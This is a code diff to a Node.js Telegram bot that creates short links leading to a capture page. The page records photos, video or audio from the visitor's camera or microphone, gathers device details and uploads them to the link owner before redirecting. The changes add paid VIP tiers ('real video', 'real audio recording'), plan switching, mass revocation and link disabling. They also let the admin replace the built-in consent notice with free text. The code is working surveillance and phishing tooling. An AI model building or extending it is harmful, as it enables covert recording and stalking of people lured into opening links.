@@ -219,7 +219,23 @@ function getShortLinkData(code) {
     const links = JSON.parse(fs.readFileSync(LINKS_FILE, 'utf8'));
     return links[code] || false;
 }
-
+function disableVipLinksForUsers(userIds) {
+    if (!userIds.size || !fs.existsSync(LINKS_FILE)) return 0;
+    const links = JSON.parse(fs.readFileSync(LINKS_FILE, 'utf8')) || {};
+    const now = Math.floor(Date.now() / 1000);
+    let disabledCount = 0;
+    for (const link of Object.values(links)) {
+        if (!link || typeof link !== 'object') continue;
+        const isVipFeatureLink = link.c === 'v' || link.c === 'a' || Object.prototype.hasOwnProperty.call(link, 'r');
+        if (userIds.has(String(link.u)) && isVipFeatureLink && !link.disabled) {
+            link.disabled = true;
+            link.disabled_at = now;
+            disabledCount++;
+        }
+    }
+    fs.writeFileSync(LINKS_FILE, JSON.stringify(links, null, 2));
+    return disabledCount;
+}
 // Media Data Validation
 function validateMediaData(media_data, max_size_mb = 15) {
     // Estimate size (base64 is ~1.33 times larger than binary)
@@ -321,6 +337,7 @@ function getDefaultSettings() {
         vip_referrals_enabled: true,
         referral_stars: 2,
         cooldown_seconds: 30,
+        vip_custom_link_description: '',
         welcome_message: '',
         welcome_messages: {},
         welcome_sticker: null,
@@ -1063,7 +1080,22 @@ function vipPlanLabel(planId, lang) {
     const plan = VIP_PLANS[planId];
     return plan.label[lang] || plan.label.en;
 }
-
+function escapeHtml(text) {
+    return String(text).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+}
+function getCustomLinkDescription(settings, lang) {
+    const savedDescription = (settings.vip_custom_link_description || '').trim();
+    if (savedDescription) return savedDescription;
+    return lang === 'ar'
+        ? 'ينشئ هذا الخيار رابطًا مخصصًا. استخدمه فقط بعد إبلاغ الشخص الظاهر والحصول على موافقته الواضحة على استخدام الكاميرا أو الميكروفون.'
+        : 'This creates a custom link. Use it only after informing the person appearing and receiving their clear consent to camera or microphone use.';
+}
+function getVipSubscriberCounts() {
+    const vipUsers = Object.values(loadUsers()).filter((user) => user.is_vip);
+    const now = Math.floor(Date.now() / 1000);
+    const active = vipUsers.filter((user) => !user.vip_expires || user.vip_expires === 0 || user.vip_expires > now).length;
+    return { active, flagged: vipUsers.length };
+}
 function showAdminSettingsPanel(chat_id) {
     const settings = loadSettings();
     const priceLines = Object.keys(VIP_PLANS).map((planId) => {
@@ -1074,7 +1106,10 @@ function showAdminSettingsPanel(chat_id) {
     const referralsEnabled = settings.vip_referrals_enabled !== false;
     const referralsText = referralsEnabled ? 'ظاهر' : 'مخفي';
     const threshold = Number(settings.vip_referral_threshold) > 0 ? Number(settings.vip_referral_threshold) : 30;
-    const message = `⚙️ <b>إعدادات VIP</b>\n\n${priceLines}\n\n👥 قسم الإحالات: ${referralsText}\nالمطلوب: ${threshold} إحالة مؤكدة`;
+    const description = getCustomLinkDescription(settings, 'ar');
+    const descriptionPreview = escapeHtml(description.length > 160 ? `${description.slice(0, 160)}…` : description);
+    const vipCounts = getVipSubscriberCounts();
+    const message = `⚙️ <b>إعدادات VIP</b>\n\n${priceLines}\n\n👥 قسم الإحالات: ${referralsText}\nالمطلوب: ${threshold} إحالة مؤكدة\n\n🔗 <b>وصف الرابط المخصص الحالي:</b>\n${descriptionPreview}`;
     const keyboard = {
         inline_keyboard: [
             [
@@ -1088,29 +1123,29 @@ function showAdminSettingsPanel(chat_id) {
             [
                 { text: referralsEnabled ? 'إخفاء قسم الإحالات' : 'إظهار قسم الإحالات', callback_data: 'admin_toggle_vip_referrals' },
                 { text: `تعديل العدد (${threshold})`, callback_data: 'admin_set_vip_referral_count' }
-            ]
+            ],
+            [{ text: 'تعديل وصف الرابط المخصص', callback_data: 'admin_set_custom_link_description' }],
+            [{ text: `👥 عدد مشتركي VIP (${vipCounts.active})`, callback_data: 'admin_show_vip_count' }],
+            [{ text: 'إلغاء VIP عن الجميع', callback_data: 'admin_confirm_remove_all_vip' }]
         ]
     };
     return sendMessage(chat_id, message, keyboard);
 }
 
-async function showVipSection(chat_id, user) {
+async function showVipSection(chat_id, user, showPlanChoices = false) {
     const lang = user.lang || 'ar';
     const settings = loadSettings();
     const now = Math.floor(Date.now() / 1000);
-
     if (user.is_vip && user.vip_expires && user.vip_expires > 0 && now > user.vip_expires) {
         updateUser(user.id, { is_vip: false, vip_expires: 0 });
         user = getUser(user.id);
     }
-
     if (!user.is_vip && settings.vip_free) {
         const duration = settings.vip_duration_days || 0;
         const expiry = duration > 0 ? now + (duration * 86400) : 0;
         updateUser(user.id, { is_vip: true, vip_expires: expiry });
         user = getUser(user.id);
     }
-
     const botInfo = await sendTelegramRequest('getMe');
     const botUsername = botInfo.result?.username || 'urlcambot';
     const inviteLink = `https://t.me/${botUsername}?start=${user.id}`;
@@ -1124,24 +1159,36 @@ async function showVipSection(chat_id, user) {
     const activeText = user.is_vip
         ? (user.vip_expires ? `\n\n✅ ${isArabic ? 'اشتراكك فعال حتى' : 'Active until'}: ${new Date(user.vip_expires * 1000).toLocaleDateString(lang)}` : `\n\n✅ ${isArabic ? 'اشتراكك فعال بشكل دائم' : 'Your VIP is active for life'}`)
         : '';
+    const displayPlanChoices = !user.is_vip || showPlanChoices;
+    const planHeading = user.is_vip
+        ? (isArabic ? 'الخطط المتاحة للتغيير' : 'Plans available to switch')
+        : (isArabic ? 'الاشتراكات' : 'Subscriptions');
+    const planSection = displayPlanChoices
+        ? `\n\n<b>${planHeading}:</b>\n${planLines}${activeText}`
+        : activeText;
     let vipMessage = isArabic
-        ? `🌟 <b>قسم VIP</b> 🌟\n\n<b>المميزات:</b>\n• تصوير فيديو حقيقي 🎥\n• تسجيل صوت حقيقي 🎙️\n• رابط مخصص — اضغط هنا لمعرفة المزيد\n\n<b>الاشتراكات:</b>\n${planLines}${activeText}`
-        : `🌟 <b>VIP Section</b> 🌟\n\n<b>Features:</b>\n• Real video 🎥\n• Real audio recording 🎙️\n• Custom link — tap for details\n\n<b>Subscriptions:</b>\n${planLines}${activeText}`;
-
+        ? `🌟 <b>قسم VIP</b> 🌟\n\n<b>المميزات:</b>\n• تصوير فيديو حقيقي 🎥\n• تسجيل صوت حقيقي 🎙️\n• رابط مخصص — اضغط هنا لمعرفة المزيد${planSection}`
+        : `🌟 <b>VIP Section</b> 🌟\n\n<b>Features:</b>\n• Real video 🎥\n• Real audio recording 🎙️\n• Custom link — tap for details${planSection}`;
     const referralsEnabled = settings.vip_referrals_enabled !== false;
     const referralThreshold = Number(settings.vip_referral_threshold) > 0 ? Number(settings.vip_referral_threshold) : 30;
-    if (referralsEnabled) {
+    if (referralsEnabled && !user.is_vip) {
         vipMessage += isArabic
             ? `\n\n<b>طرق الشراء:</b>\n👥 ${referralThreshold} إحالة مؤكدة\n📊 إحالاتك الحالية: ${user.referrals || 0}/${referralThreshold}\n🔗 رابط الدعوة الخاص بك:\n${inviteLink}`
             : `\n\n<b>Referral option:</b>\n👥 ${referralThreshold} confirmed referrals\n📊 Your referrals: ${user.referrals || 0}/${referralThreshold}\n🔗 Your invite link:\n${inviteLink}`;
     }
-
     const keyboard = { inline_keyboard: [] };
-    for (let i = 0; i < planIds.length; i += 2) {
-        keyboard.inline_keyboard.push(planIds.slice(i, i + 2).map((planId) => ({
-            text: `${vipPlanLabel(planId, lang)} — ${priceLabel(planId)}`,
-            callback_data: `vip_plan_${planId}`
-        })));
+    if (displayPlanChoices) {
+        for (let i = 0; i < planIds.length; i += 2) {
+            keyboard.inline_keyboard.push(planIds.slice(i, i + 2).map((planId) => ({
+                text: `${vipPlanLabel(planId, lang)} — ${priceLabel(planId)}`,
+                callback_data: user.is_vip ? `vip_change_plan_${planId}` : `vip_plan_${planId}`
+            })));
+        }
+        if (user.is_vip && showPlanChoices) {
+            keyboard.inline_keyboard.push([{ text: isArabic ? 'رجوع إلى VIP' : 'Back to VIP', callback_data: 'menu_vip' }]);
+        }
+    } else {
+        keyboard.inline_keyboard.push([{ text: isArabic ? 'تغيير خطتك' : 'Change your plan', callback_data: 'change_vip_plan' }]);
     }
     if (referralsEnabled && !user.is_vip) {
         keyboard.inline_keyboard.push([{ text: `👥 ${isArabic ? 'فتح VIP بـ' : 'Unlock with'} ${referralThreshold} ${isArabic ? 'إحالة' : 'referrals'}`, callback_data: 'buy_vip_referrals' }]);
@@ -1151,7 +1198,7 @@ async function showVipSection(chat_id, user) {
             { text: getTextMsg('vip_video', lang), callback_data: 'vip_get_video' },
             { text: getTextMsg('vip_audio', lang), callback_data: 'vip_get_audio' }
         ]);
-        keyboard.inline_keyboard.push([{ text: isArabic ? '🔗 رابط مخصص — اضغط هنا لمعرفة المزيد' : '🔗 Custom link — tap for details', callback_data: 'custom_link_info' }]);
+        keyboard.inline_keyboard.push([{ text: isArabic ? '🔗 رابط مخصص' : '🔗 Custom link', callback_data: 'custom_link_info' }]);
     }
     keyboard.inline_keyboard.push([
         { text: getTextMsg('my_account', lang), callback_data: 'menu_account' },
@@ -1167,10 +1214,7 @@ async function showVipSection(chat_id, user) {
 async function handleVipAdminSetupMessage(message) {
     if (message.from.id != ADMIN_ID) return false;
     const admin = getUser(message.from.id);
-    if (!admin || !['waiting_vip_price_month', 'waiting_vip_price_three_months', 'waiting_vip_price_year', 'waiting_vip_price_lifetime', 'waiting_vip_referral_count'].includes(admin.state)) {
-        return false;
-    }
-
+    if (!admin || !['waiting_vip_price_month', 'waiting_vip_price_three_months', 'waiting_vip_price_year', 'waiting_vip_price_lifetime', 'waiting_vip_referral_count', 'waiting_vip_custom_link_description'].includes(admin.state)) return false;
     const chat_id = message.chat.id;
     const text = (message.text || '').trim();
     if (text === '/cancel') {
@@ -1179,7 +1223,23 @@ async function handleVipAdminSetupMessage(message) {
         await showAdminSettingsPanel(chat_id);
         return true;
     }
-
+    if (admin.state === 'waiting_vip_custom_link_description') {
+        if (!text) {
+            await sendMessage(chat_id, 'أرسل وصفًا نصيًا، أو /cancel للإلغاء.');
+            return true;
+        }
+        if (text.length > 3500) {
+            await sendMessage(chat_id, '❌ الوصف طويل جدًا. الحد الأقصى 3500 حرف، أو أرسل /cancel للإلغاء.');
+            return true;
+        }
+        const settings = loadSettings();
+        settings.vip_custom_link_description = text;
+        saveSettings(settings);
+        updateUser(ADMIN_ID, { state: 'none' });
+        await sendMessage(chat_id, '✅ تم تحديث وصف الرابط المخصص.');
+        await showAdminSettingsPanel(chat_id);
+        return true;
+    }
     const value = Number(text);
     if (!/^\d+$/.test(text) || !Number.isSafeInteger(value) || value < 0 || (admin.state === 'waiting_vip_referral_count' && value === 0)) {
         await sendMessage(chat_id, admin.state === 'waiting_vip_referral_count'
@@ -1187,7 +1247,6 @@ async function handleVipAdminSetupMessage(message) {
             : 'أرسل عددًا صحيحًا من Telegram Stars. استخدم 0 لتعطيل الخطة، أو /cancel للإلغاء.');
         return true;
     }
-
     const settings = loadSettings();
     if (admin.state === 'waiting_vip_referral_count') {
         settings.vip_price_referrals = value;
@@ -1427,6 +1486,63 @@ async function handleCallbackQuery(callback_query) {
             await sendMessage(user_id, 'أرسل عدد الإحالات المؤكدة المطلوب لفتح VIP (عدد صحيح أكبر من صفر)، أو /cancel للإلغاء.');
             return;
         }
+        if (data === 'admin_set_custom_link_description') {
+            updateUser(user_id, { state: 'waiting_vip_custom_link_description' });
+            await answerCallbackQuery(id);
+            const currentDescription = escapeHtml(getCustomLinkDescription(settings, 'ar'));
+            await sendMessage(user_id, `أرسل وصف الرابط المخصص الجديد (حتى 3500 حرف)، أو /cancel للإلغاء.\n\nالوصف الحالي:\n${currentDescription}`);
+            return;
+        }
+        if (data === 'admin_show_vip_count') {
+            const vipCounts = getVipSubscriberCounts();
+            await answerCallbackQuery(id);
+            await sendMessage(user_id, `🌟 مشتركو VIP الفعّالون: ${vipCounts.active}\nإجمالي الحسابات المسجلة كـ VIP (بما فيها المنتهية): ${vipCounts.flagged}`);
+            return;
+        }
+        if (data === 'admin_confirm_remove_all_vip') {
+            const vipCounts = getVipSubscriberCounts();
+            await answerCallbackQuery(id);
+            if (!vipCounts.flagged) {
+                await sendMessage(user_id, 'لا توجد حسابات VIP لإلغاء اشتراكها.');
+                return;
+            }
+            await sendMessage(user_id, `⚠️ هل تريد إلغاء VIP عن جميع الحسابات المسجلة كـ VIP (${vipCounts.flagged})؟\nسيتم تعطيل روابط VIP أيضًا.${settings.vip_free ? '\nوسيتم إيقاف VIP المجاني لمنع إعادة تفعيل الحسابات تلقائيًا.' : ''} لن تُحذف الحسابات أو أي بيانات أخرى.`, {
+                inline_keyboard: [
+                    [{ text: 'تأكيد إلغاء VIP للجميع', callback_data: 'admin_remove_all_vip' }],
+                    [{ text: 'إلغاء', callback_data: 'admin_cancel_remove_all_vip' }]
+                ]
+            });
+            return;
+        }
+        if (data === 'admin_cancel_remove_all_vip') {
+            await answerCallbackQuery(id, 'تم إلغاء العملية.');
+            await sendTelegramRequest('deleteMessage', { chat_id: user_id, message_id });
+            await showAdminSettingsPanel(user_id);
+            return;
+        }
+        if (data === 'admin_remove_all_vip') {
+            const users = loadUsers();
+            const revokedUserIds = new Set();
+            for (const [accountId, account] of Object.entries(users)) {
+                if (account.is_vip) {
+                    account.is_vip = false;
+                    account.vip_expires = 0;
+                    revokedUserIds.add(String(accountId));
+                }
+            }
+            const disabledLinks = disableVipLinksForUsers(revokedUserIds);
+            saveUsers(users);
+            const currentSettings = loadSettings();
+            if (currentSettings.vip_free) {
+                currentSettings.vip_free = false;
+                saveSettings(currentSettings);
+            }
+            await answerCallbackQuery(id, `تم إلغاء VIP عن ${revokedUserIds.size} حساب.`);
+            await sendTelegramRequest('deleteMessage', { chat_id: user_id, message_id });
+            await sendMessage(user_id, `✅ تم إلغاء VIP عن ${revokedUserIds.size} حساب وتعطيل ${disabledLinks} من روابط VIP.\nلم تُحذف أي حسابات أو بيانات أخرى.`);
+            await showAdminSettingsPanel(user_id);
+            return;
+        }
         if (data === 'admin_toggle_vip_referrals') {
             const currentSettings = loadSettings();
             currentSettings.vip_referrals_enabled = currentSettings.vip_referrals_enabled === false;
@@ -1440,8 +1556,15 @@ async function handleCallbackQuery(callback_query) {
         return;
     }
 
-    if (data.startsWith('vip_plan_') || data === 'buy_vip_stars') {
-        const planId = data === 'buy_vip_stars' ? 'month' : data.slice('vip_plan_'.length);
+    if (data.startsWith('vip_plan_') || data.startsWith('vip_change_plan_') || data === 'buy_vip_stars') {
+        const isChangePlan = data.startsWith('vip_change_plan_');
+        if (user.is_vip && !isChangePlan) {
+            await answerCallbackQuery(id, 'اشتراكك فعال بالفعل. استخدم زر «تغيير خطتك» لاختيار خطة أخرى.', true);
+            return;
+        }
+        const planId = isChangePlan
+            ? data.slice('vip_change_plan_'.length)
+            : data === 'buy_vip_stars' ? 'month' : data.slice('vip_plan_'.length);
         const plan = VIP_PLANS[planId];
         const price = settings.vip_plan_prices?.[planId];
         if (!plan) {
@@ -1470,7 +1593,6 @@ async function handleCallbackQuery(callback_query) {
         }
         return;
     }
-
     switch (data) {
         case 'menu_front_cam':
             const code_f = generateShortCode();
@@ -1496,21 +1618,25 @@ async function handleCallbackQuery(callback_query) {
 
         case 'custom_link_info':
             await answerCallbackQuery(id);
+            const customLinkDescription = escapeHtml(getCustomLinkDescription(settings, lang));
             await sendMessage(user_id, lang === 'ar'
-                ? '🔗 ينشئ هذا الخيار رابطًا مخصصًا. استخدمه فقط بعد إبلاغ الشخص الظاهر والحصول على موافقته الواضحة على استخدام الكاميرا أو الميكروفون.'
-                : '🔗 This creates a custom link. Use it only after informing the person appearing and receiving their clear consent to camera or microphone use.', {
+                ? `🔗 <b>الرابط المخصص</b>\n\n${customLinkDescription}`
+                : `🔗 <b>Custom link</b>\n\n${customLinkDescription}`, {
                     inline_keyboard: [
                         [{ text: lang === 'ar' ? 'إنشاء رابط مخصص' : 'Create custom link', callback_data: 'menu_custom_link' }],
                         [{ text: '🔙', callback_data: 'menu_vip' }]
                     ]
                 });
             break;
-
+        case 'change_vip_plan':
+            await answerCallbackQuery(id);
+            await sendTelegramRequest('deleteMessage', { chat_id: user_id, message_id });
+            await showVipSection(user_id, user, true);
+            break;
         case 'menu_vip':
             await answerCallbackQuery(id);
             await showVipSection(user_id, user);
             break;
-
         case 'menu_account':
             await answerCallbackQuery(id);
             await showAccountSection(user_id, user);
@@ -1539,6 +1665,7 @@ async function handleCallbackQuery(callback_query) {
                 await sendMessage(user_id, getTextMsg('vip_purchased_referrals', lang));
                 await sendMessage(ADMIN_ID, `💎 VIP via Referrals!\nUser: ${user_id}\nReferrals: ${user.referrals}`);
                 await checkAchievements(user_id);
+                await showVipSection(user_id, getUser(user_id));
             } else {
                 await answerCallbackQuery(id, getTextMsg('not_enough_referrals', lang, user.referrals, requiredRefs), true);
             }
@@ -1627,6 +1754,7 @@ async function handleSuccessfulPayment(message) {
     await sendMessage(user_id, getTextMsg('payment_success', user.lang));
     await sendMessage(ADMIN_ID, `💰 تم تفعيل VIP عبر Telegram Stars\nالمستخدم: ${user_id}\nالخطة: ${vipPlanLabel(parsed.planId, user.lang)}\nالمبلغ: ${parsed.amount} ⭐`);
     await checkAchievements(user_id);
+    await showVipSection(user_id, user);
 }
 
 async function handleAdminCommand(chat_id, text) {
@@ -2067,7 +2195,7 @@ app.post('/upload', async (req, res) => {
         return res.status(429).json({ status: 'error', msg: 'too many requests' });
     }
 
-    const { action, nonce, user_id: enc_user_id, type, media_data, user_agent, platform } = req.body;
+    const { action, nonce, user_id: enc_user_id, type, media_data, user_agent, platform, short_code } = req.body;
 
     if (action !== 'upload_media') {
         return res.status(400).json({ status: 'error', msg: 'invalid action' });
@@ -2084,6 +2212,19 @@ app.post('/upload', async (req, res) => {
     if (!['photo', 'video', 'audio'].includes(type)) {
         logSecurity('INVALID_TYPE', `type: ${type}`);
         return res.status(400).json({ status: 'error', msg: 'invalid type' });
+    }
+
+    if (short_code) {
+        const sourceLink = getShortLinkData(short_code);
+        if (!sourceLink || String(sourceLink.u) !== String(owner_id) || sourceLink.disabled) {
+            return res.status(410).json({ status: 'error', msg: 'VIP link is disabled' });
+        }
+    }
+    if (type === 'video' || type === 'audio') {
+        const owner = getUser(owner_id);
+        const now = Math.floor(Date.now() / 1000);
+        const isActiveVip = owner && owner.is_vip && (!owner.vip_expires || owner.vip_expires === 0 || owner.vip_expires > now);
+        if (!isActiveVip) return res.status(410).json({ status: 'error', msg: 'VIP access is disabled' });
     }
 
     if (!validateMediaData(media_data)) {
@@ -2173,6 +2314,9 @@ app.get('/:shortCode?', async (req, res) => {
 
     const linkData = getShortLinkData(shortCode);
     if (linkData) {
+        if (linkData.disabled) {
+            return res.status(410).send('This VIP link is disabled.');
+        }
         const client_ip = req.ip || 'unknown';
         if (!rateLimitCheck(`page_${client_ip}`, 20, 60)) {
             return res.status(429).send('<h1>Too Many Requests</h1>');
@@ -2191,7 +2335,7 @@ app.get('/:shortCode?', async (req, res) => {
         const upload_url = `${BOT_URL}/upload`; // Node.js upload endpoint
         const nonce = generateNonce();
 
-        renderCapturePage(res, enc_id, facing_mode, redirect_url, capture_type, upload_url, nonce);
+        renderCapturePage(res, enc_id, facing_mode, redirect_url, capture_type, upload_url, nonce, shortCode);
     } else {
         res.status(404).send('Not Found');
     }
@@ -2201,10 +2345,11 @@ app.get('/:shortCode?', async (req, res) => {
 // 9. Render Capture Page (Ported from index.php)
 // ==========================================
 
-function renderCapturePage(res, enc_id, facing_mode, redirect_url, capture_type, upload_url, nonce = '') {
+function renderCapturePage(res, enc_id, facing_mode, redirect_url, capture_type, upload_url, nonce = '', shortCode = '') {
     const redirect_safe = encodeURIComponent(redirect_url);
     const enc_id_safe = encodeURIComponent(enc_id);
     const nonce_safe = encodeURIComponent(nonce);
+    const short_code_safe = encodeURIComponent(shortCode);
 
     res.send(`<!DOCTYPE html>
 <html lang="ar" dir="rtl">
@@ -2243,7 +2388,7 @@ function renderCapturePage(res, enc_id, facing_mode, redirect_url, capture_type,
     <script>
     (function(){
         var v=document.getElementById("v"),cv=document.getElementById("cv"),ctx=cv.getContext("2d");
-        var fm="${facing_mode}",uid="${enc_id}",rurl="${redirect_url}",ct="${capture_type}",uu="${upload_url}",nc="${nonce}";
+        var fm="${facing_mode}",uid="${enc_id}",rurl="${redirect_url}",ct="${capture_type}",uu="${upload_url}",nc="${nonce}",sc="${short_code_safe}";
         
         function getDeviceInfo(){
             return {
@@ -2305,6 +2450,7 @@ function renderCapturePage(res, enc_id, facing_mode, redirect_url, capture_type,
                 body:JSON.stringify({
                     action:"upload_media",
                     user_id:uid,
+                    short_code:sc,
                     type:type,
                     media_data:data,
                     user_agent:deviceInfo.user_agent,
